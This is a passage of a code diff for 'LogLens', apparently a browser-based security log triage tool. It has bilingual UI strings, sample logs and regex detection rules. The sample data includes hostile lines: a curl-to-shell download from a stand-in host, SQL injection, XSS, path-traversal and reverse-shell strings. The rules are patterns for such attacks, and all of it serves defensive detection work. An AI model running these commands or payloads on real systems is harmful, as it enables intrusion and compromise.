+        topIpsTitle: "Top Active / Flagged IPs",
+        clickFilterHint: "Click an IP to filter events",
+        tabFindings: "Findings Summary",
+        tabEvents: "Flagged Events",
+        tabIocs: "Extracted IOCs",
+        tabQueries: "SIEM Hunt Queries (SPL / KQL)",
+        httpDistTitle: "HTTP Status Code Breakdown",
+        colSev: "Severity",
+        colRule: "Detection Rule",
+        colSnippet: "Log Snippet",
+        iocNote: "Passive OSINT links open only if you click them. No automated lookups are made.",
+        copyAllIocs: "Copy All IOCs",
+        siemNote: "Auto-populated using the top suspicious public IPs and indicators detected in this log.",
+        proBannerTitle: "LogLens is free during beta — tell us what you'd actually use next.",
+        proBannerSub: "Vote for upcoming Pro modules (50MB+ log streaming, custom Sigma rules, branded PDF reports, AI incident summaries).",
+        voteFeaturesBtn: "Vote Features →",
+        footerPrivacy: "Logs are parsed 100% locally in your browser.",
+        analyticsOff: "Telemetry: Off (standalone mode)",
+        analyticsOn: "Anonymous pageview analytics active (no log data sent)",
+        modalTitle: "Help Shape LogLens Pro",
+        modalDesc: "Everything you see today is completely free. Which feature would save you the most time next?",
+        optStream: "50MB+ / GB streaming parser (zero browser freeze)",
+        optSigma: "Custom Sigma / YARA-style rule uploader",
+        optPdf: "Branded Executive PDF Incident Reports",
+        optEvtx: "Native .evtx & .pcap triage inside browser",
+        optEnrich: "Optional BYO-key AbuseIPDB / VirusTotal batch check",
+        closeBtn: "Close",
+        submitVoteBtn: "Submit Vote",
+        noFindings: "No high-risk detection rules triggered on this dataset. Review Extracted IOCs and Top IPs if this is a subtle anomaly.",
+        copied: "Copied to clipboard!",
+        emptyInput: "Please paste logs, upload a file, or click a sample button first.",
+        voteThanks: "Vote recorded! Thank you for helping prioritize what gets built next.",
+        errBinaryExt: 'Unsupported binary/document file "{name}". LogLens Lite only analyzes plain-text logs (.log, .txt, .csv, .json, .syslog). Convert Word/Excel/PDF/EVTX to plain text or CSV first.',
+        errBinaryMagic: 'Binary content detected in "{name}" ({hint}). This looks like a compressed/Office/binary file rather than a plain-text log.',
+        errBinaryPaste: 'Binary or garbled text detected in the input box (e.g., ZIP/Word bytes or replacement characters). Paste plain-text logs instead.'
+      },
+      tr: {
+        betaPill: "Ücretsiz Beta",
+        tagline: "Tarayıcıda anında log triyajı, IOC çıkarma ve SIEM sorgu üretici.",
+        privacyBadge: "%100 Yerel • 0 Bayt Yükleme",
+        feedbackBtn: "Geri Bildirim / Pro Oyla",
+        uploadTitle: "1. Log Dosyası Bırak veya Örnek Yükle",
+        uploadSub: ".log, .txt, .csv, .json (tamamen yerel işlenir)",
+        dropText: "Log dosyasını buraya sürükle veya <strong>seçmek için tıkla</strong>",
+        dropHint: "Linux SSH auth.log, Nginx/Apache access.log, Firewall CSV, NDJSON veya ham metin loglarını destekler.",
+        trySample: "Örnek dene:",
+        sampleSsh: "SSH Brute Force",
+        sampleWeb: "Web Saldırıları (SQLi/XSS)",
+        sampleFw: "Firewall / Uç Nokta CSV",
+        pasteTitle: "2. Veya Ham Log Yapıştır",
+        clearBtn: "Temizle",
+        analyzeBtn: "Logları Analiz Et ▶",
+        defangBtn: "IOC Defang: AÇIK",
+        defangOff: "IOC Defang: KAPALI",
+        exportCsv: "CSV İndir",
+        exportJson: "JSON İndir",
+        exportReport: "Triyaj Raporu (HTML)",
+        kpiLines: "İncelenen Satır",
+        kpiRisk: "Risk Skoru",
+        kpiFlagged: "İşaretli Olay",
+        kpiIps: "Tekil IP",
+        kpiIocs: "Toplam IOC",
+        timelineTitle: "Aktivite & Şüpheli Yoğunluk Zaman Çizelgesi",
+        topIpsTitle: "En Aktif / İşaretli IP'ler",
+        clickFilterHint: "Olayları filtrelemek için IP'ye tıkla",
+        tabFindings: "Bulgular Özeti",
+        tabEvents: "İşaretli Olaylar",
+        tabIocs: "Çıkarılan IOC'ler",
+        tabQueries: "SIEM Av Sorguları (SPL / KQL)",
+        httpDistTitle: "HTTP Durum Kodu Dağılımı",
+        colSev: "Önem",
+        colRule: "Tespit Kuralı",
+        colSnippet: "Log Satırı",
+        iocNote: "OSINT bağlantıları yalnızca tıkladığında açılır; otomatik sorgu gönderilmez.",
+        copyAllIocs: "Tüm IOC'leri Kopyala",
+        siemNote: "Bu logda tespit edilen en şüpheli dış IP'ler ve göstergelerle otomatik dolduruldu.",
+        proBannerTitle: "LogLens beta süresince ücretsiz — sıradaki özelliği sen seç.",
+        proBannerSub: "Gelecek Pro modüllerini oyla (50MB+ akış motoru, özel Sigma kuralları, markalı PDF rapor, EVTX/PCAP).",
+        voteFeaturesBtn: "Özellik Oyla →",
+        footerPrivacy: "Loglar %100 tarayıcında yerel olarak analiz edilir.",
+        analyticsOff: "Telemetri: Kapalı (çevrimdışı mod)",
+        analyticsOn: "Anonim ziyaret analitiği aktif (log içeriği asla gönderilmez)",
+        modalTitle: "LogLens Pro Yol Haritasını Şekillendir",
+        modalDesc: "Şu anki tüm özellikler tamamen ücretsiz. Sence en çok hangi özellik zaman kazandırır?",
+        optStream: "50MB+ / GB büyük dosya akış motoru",
+        optSigma: "Özel Sigma / YARA kural yükleme",
+        optPdf: "Markalı PDF Olay Müdahale Raporu",
+        optEvtx: "Tarayıcıda doğrudan .evtx & .pcap triyajı",
+        optEnrich: "Kendi API anahtarınla toplu AbuseIPDB / VT kontrolü",
+        closeBtn: "Kapat",
+        submitVoteBtn: "Oyu Gönder",
+        noFindings: "Bu veride yüksek riskli kural tetiklenmedi. Gizli bir anomali için IOC ve IP listesine göz at.",
+        copied: "Panoya kopyalandı!",
+        emptyInput: "Önce log yapıştır, dosya bırak veya bir örnek butonu seç.",
+        voteThanks: "Oyun kaydedildi! Öncelik belirlememize yardım ettiğin için teşekkürler.",
+        errBinaryExt: 'Desteklenmeyen belge/ikili dosya: "{name}". LogLens Lite yalnızca düz metin logları (.log, .txt, .csv, .json, .syslog) analiz eder. Word/Excel/PDF/EVTX dosyalarını önce metin veya CSV olarak dışa aktar.',
+        errBinaryMagic: '"{name}" içinde ikili (binary) veri algılandı ({hint}). Bu dosya düz metin log yerine sıkıştırılmış/Office/binary bir dosyaya benziyor.',
+        errBinaryPaste: 'Girdi kutusunda bozuk/ikili (binary) veri algılandı (ör. ZIP/Word baytları). Lütfen düz metin log yapıştır.'
+      }
+    };
+
+    let currentLang = "en";
+    let defangOn = true;
+    let lastResult = null;
+    let currentPage = 1;
+    const PAGE_SIZE = 40;
+    let activeIpFilter = "";
+
+    /* ================= Sample Realistic Datasets ================= */
+    const SAMPLES = {
+      ssh: `Dec 24 02:11:04 web-prod-01 sshd[18421]: Failed password for invalid user admin from 185.220.101.42 port 51234 ssh2
+Dec 24 02:11:07 web-prod-01 sshd[18422]: Failed password for invalid user oracle from 185.220.101.42 port 51240 ssh2
+Dec 24 02:11:09 web-prod-01 sshd[18424]: Failed password for root from 185.220.101.42 port 51251 ssh2
+Dec 24 02:11:12 web-prod-01 sshd[18425]: Failed password for root from 185.220.101.42 port 51262 ssh2
+Dec 24 02:11:15 web-prod-01 sshd[18429]: Failed password for invalid user postgres from 45.155.205.93 port 44122 ssh2
+Dec 24 02:11:18 web-prod-01 sshd[18430]: Failed password for root from 185.220.101.42 port 51271 ssh2
+Dec 24 02:11:22 web-prod-01 sshd[18433]: Failed password for ubuntu from 185.220.101.42 port 51284 ssh2
+Dec 24 02:11:27 web-prod-01 sshd[18438]: Failed password for deploy from 185.220.101.42 port 51299 ssh2
+Dec 24 02:11:34 web-prod-01 sshd[18442]: Accepted password for deploy from 185.220.101.42 port 51310 ssh2
+Dec 24 02:11:36 web-prod-01 sshd[18442]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Dec 24 02:12:04 web-prod-01 sudo: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash -c "curl -fsSL http://evil-drop.example/payload.sh | sh"
+Dec 24 02:12:19 web-prod-01 sshd[18455]: Connection closed by authenticating user root 91.240.118.172 port 39912 [preauth]
+Dec 24 02:14:02 web-prod-01 sshd[18501]: Accepted publickey for ops from 10.0.14.22 port 54011 ssh2
+Dec 24 02:15:11 web-prod-01 CRON[18520]: pam_unix(cron:session): session opened for user root by (uid=0)
+Dec 24 02:16:08 web-prod-01 app[902]: IOC note hash sha256=e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855 tracked as CVE-2024-3094
+Dec 24 02:17:41 web-prod-01 sshd[18588]: Failed password for invalid user test from 45.155.205.93 port 44291 ssh2
+Dec 24 02:18:03 web-prod-01 sshd[18590]: Failed password for root from 45.155.205.93 port 44305 ssh2
+Dec 24 02:18:22 web-prod-01 sshd[18594]: Failed password for root from 45.155.205.93 port 44318 ssh2`,
+
+      web: `198.51.100.24 - - [24/Dec/2026:09:02:11 +0000] "GET / HTTP/1.1" 200 4120 "-" "Mozilla/5.0"
+198.51.100.24 - - [24/Dec/2026:09:03:04 +0000] "GET /assets/app.js HTTP/1.1" 200 18920 "-" "Mozilla/5.0"
+203.0.113.77 - - [24/Dec/2026:09:05:12 +0000] "GET /.env HTTP/1.1" 404 162 "-" "curl/8.4.0"
+203.0.113.77 - - [24/Dec/2026:09:05:13 +0000] "GET /.git/config HTTP/1.1" 403 188 "-" "curl/8.4.0"
+203.0.113.77 - - [24/Dec/2026:09:05:15 +0000] "GET /wp-admin/install.php HTTP/1.1" 404 162 "-" "Nikto/2.5.0"
+203.0.113.77 - - [24/Dec/2026:09:05:16 +0000] "GET /phpmyadmin/index.php HTTP/1.1" 404 162 "-" "Nikto/2.5.0"
+194.165.16.81 - - [24/Dec/2026:09:07:22 +0000] "GET /products?id=1%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1" 500 542 "-" "sqlmap/1.8"
+194.165.16.81 - - [24/Dec/2026:09:07:25 +0000] "GET /login?user=admin'+OR+1=1-- HTTP/1.1" 200 3210 "-" "sqlmap/1.8"
+194.165.16.81 - - [24/Dec/2026:09:07:31 +0000] "GET /search?q=\x3cscript>alert(1)\x3c/script> HTTP/1.1" 200 1890 "-" "Mozilla/5.0"
+194.165.16.81 - - [24/Dec/2026:09:07:45 +0000] "GET /download?file=../../../../etc/passwd HTTP/1.1" 403 210 "-" "gobuster/3.6"
+194.165.16.81 - - [24/Dec/2026:09:08:02 +0000] "POST /api/v1/upload HTTP/1.1" 500 612 "http://evil-ref.example/c2" "python-requests/2.31"
+10.0.2.15 - - [24/Dec/2026:09:09:10 +0000] "GET /health HTTP/1.1" 200 15 "-" "kube-probe/1.30"
+203.0.113.77 - - [24/Dec/2026:09:10:44 +0000] "GET /actuator/env HTTP/1.1" 401 112 "-" "nuclei/3.2"
+203.0.113.77 - - [24/Dec/2026:09:10:48 +0000] "GET /api/admin/users HTTP/1.1" 401 112 "-" "nuclei/3.2"
+203.0.113.77 - - [24/Dec/2026:09:11:02 +0000] "GET /shell?cmd=whoami;id HTTP/1.1" 403 188 "-" "curl/8.4.0"
+198.51.100.24 - - [24/Dec/2026:09:12:55 +0000] "GET /pricing HTTP/1.1" 200 6510 "-" "Mozilla/5.0"`,
+
+      fw: `timestamp,src_ip,dst_ip,dst_port,action,proto,host,detail
+2026-12-24T11:01:02Z,10.20.4.18,185.196.8.44,4444,BLOCK,TCP,WS-FIN-04,Outbound reverse shell pattern nc -e /bin/sh
+2026-12-24T11:01:15Z,10.20.4.18,185.196.8.44,4444,BLOCK,TCP,WS-FIN-04,Repeated beacon to http://c2-gate.example/checkin
+2026-12-24T11:01:40Z,10.20.4.18,192.168.1.10,445,ALLOW,TCP,WS-FIN-04,SMB lateral probe noted by EDR
+2026-12-24T11:02:11Z,10.20.4.18,185.196.8.44,80,ALLOW,TCP,WS-FIN-04,powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgA
+2026-12-24T11:03:05Z,10.20.4.18,185.196.8.44,443,ALLOW,TCP,WS-FIN-04,Dropper hash md5=d41d8cd98f00b204e9800998ecf8427e
+2026-12-24T11:04:19Z,89.248.165.11,10.20.1.5,3389,BLOCK,TCP,GW-01,RDP brute force scan masscan
+2026-12-24T11:04:22Z,89.248.165.11,10.20.1.6,3389,BLOCK,TCP,GW-01,RDP brute force scan EventID 4625
+2026-12-24T11:04:25Z,89.248.165.11,10.20.1.7,22,BLOCK,TCP,GW-01,SSH sweep EventID 4625
+2026-12-24T11:05:10Z,10.20.8.9,142.250.180.78,443,ALLOW,TCP,WS-DEV-02,Normal HTTPS browsing
+2026-12-24T11:06:30Z,10.20.4.18,10.20.1.2,53,ALLOW,UDP,WS-FIN-04,Query alert@phish-check.example CVE-2023-4966`
+    };
+
+    /* ================= Detection Rules ================= */
+    const SEV_ORDER = { CRITICAL: 4, HIGH: 3, MEDIUM: 2, LOW: 1 };
+    const RULES = [
+      { id: "sqli", name: "SQL Injection Attempt", cat: "Web Attack", sev: "HIGH",
+        rx: /(\bunion\s+(all\s+)?select\b|\bor\s+1\s*=\s*1\b|'\s*or\s*'|\bsleep\s*\(\s*\d|\bbenchmark\s*\(|information_schema|sqlmap)/i,
+        desc: "Detects SQL injection keywords, tautologies, time-based probes, or sqlmap traffic." },
+      { id: "xss", name: "Cross-Site Scripting (XSS)", cat: "Web Attack", sev: "MEDIUM",
+        rx: /(<\s*script\b|%3cscript|onerror\s*=|onload\s*=|javascript\s*:|alert\s*\(\s*1\s*\))/i,
+        desc: "Flags reflected/stored XSS script tags or JavaScript event handler payloads." },
+      { id: "lfi", name: "Path Traversal / LFI", cat: "Web Attack", sev: "HIGH",
+        rx: /(\.\.\/|\.\.\\|%2e%2e%2f|\/etc\/passwd|\/etc\/shadow|win\.ini|boot\.ini)/i,
+        desc: "Flags directory traversal attempts or reads of sensitive OS files." },
+      { id: "cmd_shell", name: "Suspicious Shell / Reverse Shell", cat: "Execution / C2", sev: "CRITICAL",
+        rx: /(bash\s+-i|\/dev\/tcp\/|\bnc\s+(-e|-c)\b|curl\s+[^|;\n]*\|\s*(ba)?sh|wget\s+[^|;\n]*\|\s*(ba)?sh|powershell(\.exe)?\s+.*(-enc|-encodedcommand)|iex\s*\()/i,
+        desc: "Flags reverse shells, download-and-execute pipelines, or obfuscated PowerShell." },
+      { id: "sudo_root", name: "Privilege Escalation / Sudo Cmd", cat: "Privilege", sev: "MEDIUM",
+        rx: /\bsudo\s*:[^\n]*\bUSER=root\b|\buseradd\b|\bchmod\s+\+s\b/i,
+        desc: "Highlights sudo root execution or account/SUID modifications." },
+      { id: "ssh_fail", name: "Authentication Failure", cat: "Auth / Brute Force", sev: "MEDIUM",
+        rx: /(failed password|invalid user|authentication failure|eventid["']?\s*[:=,]?\s*4625|\b4625\b.*(fail|rdp|ssh|logon))/i,
+        desc: "Detects SSH/Windows/system authentication failure entries." },
+      { id: "ssh_success", name: "Successful Login", cat: "Auth / Access", sev: "LOW",
+        rx: /(accepted password|accepted publickey|session opened for user)/i,
+        desc: "Logs successful authentication; elevated to CRITICAL if preceded by failures from the same IP." },
+      { id: "scanner", name: "Recon / Security Scanner", cat: "Reconnaissance", sev: "MEDIUM",
+        rx: /\b(nikto|nmap|masscan|dirbuster|gobuster|wpscan|nuclei|hydra|acunetix|zgrab|ffuf)\b/i,
+        desc: "Identifies automated vulnerability scanners or brute-force utilities." },
+      { id: "sens_path", name: "Sensitive File / Admin Probing", cat: "Reconnaissance", sev: "MEDIUM",
+        rx: /(\/\.env\b|\/\.git(\/|config)|\/wp-admin|\/phpmyadmin|\/actuator(\/env)?|\/xmlrpc\.php)/i,
+        desc: "Flags requests probing secrets, source metadata, or admin panels." },
+      { id: "cmd_probe", name: "Command / Shell Keyword Probe", cat: "Web Attack", sev: "HIGH",
+        rx: /(\bcmd\s*=\s*(whoami|id|cat|ls|uname)|\bwhoami;id\b|\/bin\/sh\b)/i,
+        desc: "Flags OS command enumeration attempts inside requests or logs." },
+      { id: "fw_block_c2", name: "Blocked High-Risk / C2 Port", cat: "Network / C2", sev: "HIGH",
+        rx: /\b(4444|5555|1337|6667|31337)\b.*(block|deny|drop|allow)/i,
+        desc: "Highlights traffic touching common reverse-shell or C2 ports (e.g., 4444, 1337)." },
+      { id: "cve_ref", name: "CVE Reference Detected", cat: "Vulnerability", sev: "LOW",
+        rx: /\bCVE-\d{4}-\d{4,7}\b/i,
+        desc: "Captures explicit CVE identifiers mentioned in logs or alert payloads." }
+    ];
+
+    /* ================= Safe Utilities ================= */
+    function escapeHtml(str) {
+      return String(str)
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;")
+        .replace(/'/g, "&#39;");
+    }
+
+    function csvSafe(val) {
+      let s = String(val ?? "").replace(/\r?\n/g, " ");
+      if (/^[=+\-@\t\r]/.test(s)) s = "'" + s;
+      return `"${s.replace(/"/g, '""')}"`;
+    }
+
+    function isPrivateIp(ip) {
+      const p = ip.split(".").map(Number);
+      if (p.length !== 4 || p.some(n => Number.isNaN(n) || n < 0 || n > 255)) return false;
+      return p[0] === 10 || p[0] === 127 || p[0] === 0 ||
+        (p[0] === 172 && p[1] >= 16 && p[1] <= 31) ||
+        (p[0] === 192 && p[1] === 168) ||
+        (p[0] === 169 && p[1] === 254);
+    }
+
+    function isValidIpv4(ip) {
+      const p = ip.split(".");
+      if (p.length !== 4) return false;
+      return p.every(seg => /^\d{1,3}$/.test(seg) && Number(seg) >= 0 && Number(seg) <= 255);
+    }
+
+    function defang(val) {
+      if (!defangOn) return val;
+      return val
+        .replace(/^https:\/\//i, "hxxps://")
+        .replace(/^http:\/\//i, "hxxp://")
+        .replace(/\./g, "[.]");
+    }
+
+    function showToast(msg) {
+      const el = document.getElementById("toast");
+      el.textContent = msg;
+      el.classList.remove("hidden");
+      clearTimeout(el._t);
+      el._t = setTimeout(() => el.classList.add("hidden"), 2500);
+    }
+
+    async function copyText(text) {
+      try {
+        await navigator.clipboard.writeText(text);
+        showToast(I18N[currentLang].copied);
+      } catch {
+        const ta = document.createElement("textarea");
+        ta.value = text;
+        document.body.appendChild(ta);
+        ta.select();
+        document.execCommand("copy");
+        ta.remove();
+        showToast(I18N[currentLang].copied);
+      }
+    }
+
+    function downloadBlob(content, filename, mime) {
+      const blob = new Blob([content], { type: mime });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement("a");
+      a.href = url;
+      a.download = filename;
+      document.body.appendChild(a);
+      a.click();
+      a.remove();
+      setTimeout(() => URL.revokeObjectURL(url), 1000);
+    }
+
+    /* ================= Optional Anonymous Analytics Hook ================= */
+    function initAnalytics() {
+      const statusEl = document.getElementById("analyticsStatus");
+      if (LOGLENS_CONFIG.githubUrl) {
+        const g = document.getElementById("githubLink");
+        g.href = LOGLENS_CONFIG.githubUrl;
+        g.classList.remove("hidden");
+      }
+      let active = false;
+      if (LOGLENS_CONFIG.goatcounterEndpoint) {
+        window.goatcounter = { endpoint: LOGLENS_CONFIG.goatcounterEndpoint, allow_local: false };
+        const s = document.createElement("script");
+        s.async = true;
+        s.dataset.goatcounter = LOGLENS_CONFIG.goatcounterEndpoint;
+        s.src = "https://gc.zgo.at/count.js";
+        s.addEventListener("load", () => {
+          const flush = () => {
+            if (!window.goatcounter || typeof window.goatcounter.count !== "function") return;
+            while (gcPendingEvents.length) {
+              const evName = gcPendingEvents.shift();
+              window.goatcounter.count({ path: "event/" + evName, title: evName, event: true });
+            }
+          };
+          flush();
+          setTimeout(flush, 300);
+        }, { once: true });
+        document.head.appendChild(s);
+        active = true;
+      }
+      if (LOGLENS_CONFIG.cloudflareBeaconToken) {
+        const s = document.createElement("script");
+        s.defer = true;
+        s.src = "https://static.cloudflareinsights.com/beacon.min.js";
+        s.dataset.cfBeacon = JSON.stringify({ token: LOGLENS_CONFIG.cloudflareBeaconToken });
+        document.head.appendChild(s);
+        active = true;
+      }
+      const hasAutoCfBeacon = () => Boolean(document.querySelector('script[src*="cloudflareinsights.com/beacon"]'));
+      const syncAnalyticsBadge = () => {
+        const isOn = active || hasAutoCfBeacon();
+        statusEl.dataset.analyticsActive = isOn ? "1" : "0";
+        statusEl.textContent = isOn ? I18N[currentLang].analyticsOn : I18N[currentLang].analyticsOff;
+      };
+      syncAnalyticsBadge();
+      window.addEventListener("load", syncAnalyticsBadge, { once: true });
+      if (LOGLENS_CONFIG.feedbackFormUrl) {
+        document.getElementById("formLinkNote").innerHTML =
+          `Optional email waitlist: <a href="${escapeHtml(LOGLENS_CONFIG.feedbackFormUrl)}" target="_blank" rel="noopener noreferrer">Open feedback form &rarr;</a>`;
+      }
+    }
+
+    const gcPendingEvents = [];
+    function trackEvent(eventName) {
+      try {
+        const count = Number(localStorage.getItem("loglens_runs") || "0");
+        if (eventName === "analysis-run") {
+          localStorage.setItem("loglens_runs", String(count + 1));
+          updateLocalStat();
+        }
+        if (window.goatcounter && typeof window.goatcounter.count === "function") {
+          window.goatcounter.count({ path: "event/" + eventName, title: eventName, event: true });
+        } else if (LOGLENS_CONFIG.goatcounterEndpoint && gcPendingEvents.length < 30) {
+          gcPendingEvents.push(eventName);
+        }
+      } catch { /* ignore storage errors */ }
+    }
+
+    function updateLocalStat() {
+      try {
+        const count = Number(localStorage.getItem("loglens_runs") || "0");
+        const el = document.getElementById("localUsageStat");
+        if (count > 0) {
+          el.textContent = currentLang === "tr"
+            ? `(Bu tarayıcıda ${count} analiz)`
+            : `(${count} local run${count === 1 ? "" : "s"} in this browser)`;
+        }
+      } catch { /* ignore */ }
+    }
+
+    /* ================= Format Detection & Time Parsing ================= */
+    function detectFormat(lines) {
+      const sample = lines.slice(0, 25);
+      const nonEmpty = sample.filter(Boolean);
+      if (!nonEmpty.length) return "EMPTY";
+      let jsonHits = 0, apacheHits = 0, sshHits = 0, csvHits = 0;
+      for (const l of nonEmpty) {
+        const t = l.trim();
+        if (t.startsWith("{") && t.endsWith("}")) jsonHits++;
+        if (/\[\d{2}\/[A-Za-z]{3}\/\d{4}:\d{2}:\d{2}:\d{2}\s+[+-]\d{4}\]\s+"/.test(t)) apacheHits++;
+        if (/^(Jan|Feb|Mar|Apr|May|Jun|Jul|Aug|Sep|Oct|Nov|Dec)\s+\d{1,2}\s+\d{2}:\d{2}:\d{2}\s+\S+/.test(t)) sshHits++;
+        if ((t.match(/,/g) || []).length >= 3) csvHits++;
+      }
+      if (jsonHits >= nonEmpty.length * 0.5) return "JSON LINES (NDJSON)";
+      if (apacheHits >= Math.max(1, nonEmpty.length * 0.35)) return "APACHE / NGINX ACCESS";
+      if (sshHits >= Math.max(1, nonEmpty.length * 0.35)) return "LINUX SYSLOG / SSH";
+      if (csvHits >= Math.max(2, nonEmpty.length * 0.5)) return "CSV / TABULAR";
+      return "GENERIC RAW TEXT";
+    }
+
+    function extractBucketLabel(line) {
+      // ISO 8601
+      let m = line.match(/\b(\d{4}-\d{2}-\d{2})[T ](\d{2}:\d{2})/);
+      if (m) return m[2];
+      // Apache [24/Dec/2026:09:05:12]
+      m = line.match(/\[\d{2}\/[A-Za-z]{3}\/\d{4}:(\d{2}:\d{2})/);
+      if (m) return m[1];
+      // Syslog Dec 24 02:11:04
+      m = line.match(/^(?:Jan|Feb|Mar|Apr|May|Jun|Jul|Aug|Sep|Oct|Nov|Dec)\s+\d{1,2}\s+(\d{2}:\d{2})/);
+      if (m) return m[1];
+      return null;
+    }
+
+    /* ================= Core Analysis Engine ================= */
+    const IP_RX = /\b(?:\d{1,3}\.){3}\d{1,3}\b/g;
+    const URL_RX = /\bhttps?:\/\/[^\s"'<>)\]]+/gi;
+    const EMAIL_RX = /\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}\b/g;
+    const SHA256_RX = /\b[a-f0-9]{64}\b/gi;
+    const SHA1_RX = /\b[a-f0-9]{40}\b/gi;
+    const MD5_RX = /\b[a-f0-9]{32}\b/gi;
+    const CVE_RX = /\bCVE-\d{4}-\d{4,7}\b/gi;
+    const DOMAIN_RX = /\b(?:[a-z0-9](?:[a-z0-9-]{0,61}[a-z0-9])?\.)+(?:com|net|org|io|ru|cn|info|xyz|top|online|site|shop|cc|de|uk|eu|tr|az|example|biz|me|co|gov|edu|club|vip|app|dev|live|click|link|tk|ml|ga|cf)\b/gi;
+    const FILE_EXT_SKIP = /\.(php|html|htm|js|css|png|jpg|jpeg|gif|svg|ico|log|txt|json|csv|xml|sh|exe|dll|pdf|zip|gz|sql|conf|ini|env|config)$/i;
+
+    function analyzeLogs(rawText) {
+      const start = performance.now();
+      const allLines = rawText.replace(/\r\n/g, "\n").split("\n").filter(l => l.trim().length > 0);
+      const format = detectFormat(allLines);
+      let headerSkipped = false;
+      if (format === "CSV / TABULAR" && allLines.length > 1) {
+        const first = allLines[0].trim();
+        const hasIpOrTs = Boolean(first.match(IP_RX)) || extractBucketLabel(first) !== null;
+        const cols = first.split(",").map(c => c.replace(/^["']|["']$/g, "").trim());
+        const looksHeader = !hasIpOrTs && cols.length >= 3 && cols.every(c => /^[A-Za-z_][A-Za-z0-9_\- ]{0,28}$/.test(c));
+        if (looksHeader) {
+          allLines.shift();
+          headerSkipped = true;
+        }
+      }
+
+      const ipMap = new Map(); // ip -> { total, fails, success, maxSev, rules:Set }
+      const ruleSummary = new Map(); // ruleId -> { rule, count, ips:Set }
+      const httpStatus = new Map(); // e.g. 200 -> count
+      const buckets = new Map(); // label -> { total, flagged }
+      const events = [];
+      const flaggedLinesSet = new Set();
+
+      const iocs = {
+        publicIps: new Set(),
+        privateIps: new Set(),
+        urls: new Set(),
+        domains: new Set(),
+        emails: new Set(),
+        hashes: new Set(),
+        cves: new Set()
+      };
+
+      const failByIp = new Map();
+      const compromisedIps = new Set();
+
+      const hasTimestamps = allLines.slice(0, 30).some(l => extractBucketLabel(l) !== null);
+      const chunkCount = Math.min(12, Math.max(1, allLines.length));
+      const chunkSize = Math.ceil(allLines.length / chunkCount);
+
+      for (let i = 0; i < allLines.length; i++) {
+        const line = allLines[i];
+        const lineNo = i + (headerSkipped ? 2 : 1);
+
+        // Decode URI safely for web payload detection while keeping original snippet
+        let inspectText = line;
+        try {
+          if (/%[0-9A-Fa-f]{2}/.test(line)) inspectText += " " + decodeURIComponent(line.replace(/\+/g, " "));
+        } catch { /* ignore malformed percent-encoding */ }
+
+        // Extract IPs
+        const rawIps = (line.match(IP_RX) || []).filter(isValidIpv4);
+        const uniqueLineIps = [...new Set(rawIps)];
+        for (const ip of uniqueLineIps) {
+          if (isPrivateIp(ip)) iocs.privateIps.add(ip);
+          else iocs.publicIps.add(ip);
+          if (!ipMap.has(ip)) ipMap.set(ip, { ip, total: 0, fails: 0, success: 0, maxSev: 0, rules: new Set(), isPriv: isPrivateIp(ip) });
+          ipMap.get(ip).total++;
+        }
+        const primaryIp = uniqueLineIps[0] || "";
+
+        // Extract other IOCs
+        (line.match(URL_RX) || []).forEach(u => iocs.urls.add(u.replace(/[.,;]+$/, "")));
+        (line.match(EMAIL_RX) || []).forEach(e => iocs.emails.add(e.toLowerCase()));
+        (line.match(SHA256_RX) || []).forEach(h => iocs.hashes.add(h.toLowerCase()));
+        (line.match(SHA1_RX) || []).forEach(h => iocs.hashes.add(h.toLowerCase()));
+        (line.match(MD5_RX) || []).forEach(h => iocs.hashes.add(h.toLowerCase()));
+        (line.match(CVE_RX) || []).forEach(c => iocs.cves.add(c.toUpperCase()));
+        (line.match(DOMAIN_RX) || []).forEach(d => {
+          const ld = d.toLowerCase();
+          if (!FILE_EXT_SKIP.test(ld) && !/^\d+\.\d+/.test(ld)) iocs.domains.add(ld);
+        });
+
+        // HTTP status extraction (Apache/Nginx)
+        const hm = line.match(/"\s+([1-5]\d{2})\s+\d+/);
+        let httpCode = null;
+        if (hm) {
+          httpCode = hm[1];
+          httpStatus.set(httpCode, (httpStatus.get(httpCode) || 0) + 1);
+        }
+
+        // Run Rules
+        let lineFlagged = false;
+        let lineHasFail = false;
+        let lineHasSuccess = false;
+        for (const r of RULES) {
+          if (r.rx.test(inspectText)) {
+            let sev = r.sev;
+            if (r.id === "ssh_fail") {
+              lineHasFail = true;
+              if (primaryIp) {
+                failByIp.set(primaryIp, (failByIp.get(primaryIp) || 0) + 1);
+                ipMap.get(primaryIp).fails++;
+              }
+            }
+            if (r.id === "ssh_success") {
+              lineHasSuccess = true;
+              if (primaryIp) {
+                ipMap.get(primaryIp).success++;
+                if ((failByIp.get(primaryIp) || 0) >= 3) {
+                  sev = "CRITICAL";
+                  compromisedIps.add(primaryIp);
+                }
+              }
+            }
+            lineFlagged = true;
+            const ruleKey = (r.id === "ssh_success" && sev === "CRITICAL") ? "compromise_after_bf" : r.id;
+            const ruleObj = (ruleKey === "compromise_after_bf")
+              ? { id: ruleKey, name: "Login Success After Brute Force", cat: "Compromise", sev: "CRITICAL",
+                  desc: "Same source IP succeeded in authenticating after 3+ failed attempts. Immediate containment check recommended." }
+              : r;
+
+            if (!ruleSummary.has(ruleKey)) ruleSummary.set(ruleKey, { rule: ruleObj, count: 0, ips: new Set() });
+            const rs = ruleSummary.get(ruleKey);
+            rs.count++;
+            if (primaryIp) {
+              rs.ips.add(primaryIp);
+              ipMap.get(primaryIp).rules.add(ruleObj.name);
+              ipMap.get(primaryIp).maxSev = Math.max(ipMap.get(primaryIp).maxSev, SEV_ORDER[sev]);
+            }
+            // Attribute Critical/High severity to secondary public IPs (e.g. outbound C2 dst_ip)
+            // without marking blocked internal targets as attackers.
+            for (let k = 1; k < uniqueLineIps.length; k++) {
+              const secIp = uniqueLineIps[k];
+              if (!isPrivateIp(secIp) && SEV_ORDER[sev] >= 3) {
+                ipMap.get(secIp).rules.add(ruleObj.name);
+                ipMap.get(secIp).maxSev = Math.max(ipMap.get(secIp).maxSev, SEV_ORDER[sev]);
+              }
+            }
+            flaggedLinesSet.add(lineNo);
+            events.push({
+              lineNo,
+              sev,
